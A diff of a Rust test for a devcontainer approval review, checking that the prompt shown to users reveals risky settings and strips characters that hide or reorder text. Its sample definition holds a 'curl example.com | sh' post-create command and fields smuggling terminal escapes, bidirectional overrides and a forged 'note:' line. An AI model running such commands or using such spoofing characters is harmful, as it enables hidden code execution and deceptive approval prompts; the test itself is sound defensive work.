@@ -2,7 +2,7 @@
 //! it opens up.
 
 use super::{scratch, write};
-use crate::devcontainer::approval::{check, review};
+use crate::devcontainer::approval::check;
 use crate::devcontainer::{Approvals, Checked, Config, Messages, Source};
 use std::path::Path;
 
@@ -71,19 +71,37 @@ fn the_review_shows_what_the_definition_opens_up() {
     let root = scratch("review");
     let outside = root.join("outside");
     std::fs::create_dir_all(&outside).unwrap();
+    // With characters that erase or reorder text, or start a line, wherever a definition can put
+    // them.
     let definition = serde_json::json!({
-        "build": { "dockerfile": "Dockerfile", "context": "../outside" },
-        "containerEnv": { "TOKEN": "${localEnv:LOCALAPPDATA}" },
+        "build": { "dockerfile": "x\u{1b}[2K/../Dockerfile", "context": "../outside" },
+        "containerEnv": {
+            "TOKEN": "${localEnv:LOCALAPPDATA}",
+            "FORGED": "${localEnv:X\nnote: forged}",
+            "KEY\u{9b}2K": "value\u{202e}",
+        },
         "mounts": [{ "type": "bind", "source": outside, "target": "/outside" }],
         "forwardPorts": [5432],
         "postCreateCommand": "curl example.com | sh",
     });
-    let workspace = root.join("app");
+    let workspace = root.join("app\u{2066}");
     write(workspace.join("devcontainer.json"), &definition.to_string());
-    write(workspace.join("Dockerfile"), "FROM a\nRUN from-the-dockerfile");
+    write(workspace.join("Dockerfile"), "FROM a\nRUN from-the-dockerfile\nRUN b \u{1b}[1A\u{1b}[2K\rRUN c");
     let source = Source::read(&workspace.join("devcontainer.json"), &workspace).unwrap();
 
-    let review = review(None, &source, &workspace);
+    let approvals = Approvals::in_dir(root.join("approved"));
+    let mut asked = String::new();
+    let _ = check(&approvals, &source, TEMPLATE.0, &workspace, &Messages::new(|_| {}), &mut |text| {
+        asked = text.to_string();
+        Some(false)
+    });
+    let review: Vec<&str> = asked.split('\n').map(str::trim_start).collect();
+    let alters_text = |c: char| {
+        (c.is_control() && c != '\t')
+            || matches!(c, '\u{61c}' | '\u{200e}' | '\u{200f}' | '\u{2028}'..='\u{202e}' | '\u{2066}'..='\u{2069}')
+    };
+    let altered: Vec<_> = review.iter().filter(|line| line.contains(alters_text)).collect();
+    assert!(altered.is_empty(), "a terminal would hide or reorder text: {altered:#?}");
     let notes = review.iter().filter(|line| line.starts_with("note: ")).count();
     assert_eq!(notes, 4, "the variable, the mount, the port and the build context: {review:#?}");
     for shown in ["LOCALAPPDATA", "5432", "curl example.com | sh", "RUN from-the-dockerfile"] {
